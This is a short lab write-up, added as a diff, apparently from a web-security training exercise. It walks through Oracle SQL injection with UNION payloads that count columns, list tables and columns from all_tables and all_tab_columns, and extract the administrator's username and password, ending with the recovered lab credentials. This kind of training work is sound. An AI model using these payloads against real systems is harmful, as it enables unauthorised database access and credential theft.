@@ -1,0 +1,33 @@
+Lab: SQL injection attack, listing the database contents on Oracle
+
+Goal :
+-find no of table
+- then find no of columns
+- find username and password
+-login as administrator
+
+Analysis :
+
+1. Find number of columns : 
+' order by 3-- -> internal server error
+3-2=2
+
+2. Find datatype of columns : 
+' UNION SELECT 'a', 'b' from dual-- -> 200 OK
+
+3. Outout the list of table name in database : 
+' UNION SELECT table_name, NULL FROM all_tables--
+
+USERS_KBKNRW
+
+4. Output the columns names of the table : 
+' UNION select column_name, NULL FROM all_tab_columns WHERE table_name = 'USERS_KBKNRW'--
+
+USERNAME_QPIXUH
+PASSWORD_UWSIDU
+
+5. Output the username and password : 
+' UNION SELECT USERNAME_QPIXUH, PASSWORD_UWSIDU from USERS_KBKNRW--
+
+administrator
+uyytr0re8lk0ij4ex39s
